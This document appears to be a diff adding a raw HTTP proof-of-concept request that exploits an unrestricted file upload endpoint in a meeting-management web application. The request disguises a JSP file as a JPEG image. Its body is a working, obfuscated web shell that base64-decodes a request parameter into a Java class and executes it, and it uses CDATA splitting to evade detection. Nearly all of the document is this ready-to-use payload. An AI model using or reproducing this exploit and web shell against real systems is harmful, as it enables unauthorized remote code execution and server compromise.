@@ -1,0 +1,48 @@
+POST /manage/mobiMeetingApp/uploadMeetingFile.do HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 1597
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryFfJZ4PlAZBixjELj
+Token: xxxxxxxxxxxxxxxxx
+
+------WebKitFormBoundaryFfJZ4PlAZBixjELj
+Content-Disposition: form-data; name="file"; filename="info.jsp"
+Content-Type: image/jpeg
+
+<?xml version="1.0" encoding="UTF-8"?>
+<jsp:root xmlns:jsp="http://java.sun.com/JSP/Page" version="1.2">
+    <jsp:declaration>
+        class U extends ClassLoader {
+            U(ClassLoader c) {
+                super(c);
+            }
+            public Class GnDlLQpR(byte[] b) {
+                return super.defineClass(b, 0, b.length);
+            }
+        }
+
+        public byte[] KWPXeYqY(String str) throws Exception {
+            try {
+                Class HnktBjpK = Class.forName("sun.misc.BASE64Decoder");
+                return (byte[]) HnktBjpK.getMethod("decodeBuffer", String.class).invoke(HnktBjpK.newInstance(), str);
+            } catch (Exception e) {
+                Class HnktBjpK = Class.forName("java.util.Base64");
+                Object cUASwQYK = HnktBjpK.getMethod("getDecoder").invoke(null);
+                return (byte[]) cUASwQYK.getClass().getMethod("decode", String.class).invoke(cUASwQYK, str);
+            }
+        }
+        Thread cT = Thread.currentThread();
+        ClassLoader BfDrVfLM = cT.getContextClassLoader();
+    </jsp:declaration>
+
+    <jsp:scriptlet>
+        String boWqnWUy = requ<![CDATA[est]]>.getParameter("asdowi243");
+        if (boWqnWUy != null) {
+            Class IFwYZevI = new U(BfDrVfLM).GnDlLQpR(KWPXeYqY(boWqnWUy));
+            IFwYZevI.newInstance().equals(pageContext);
+        }
+    </jsp:scriptlet>
+</jsp:root>
+
+------WebKitFormBoundaryFfJZ4PlAZBixjELj--
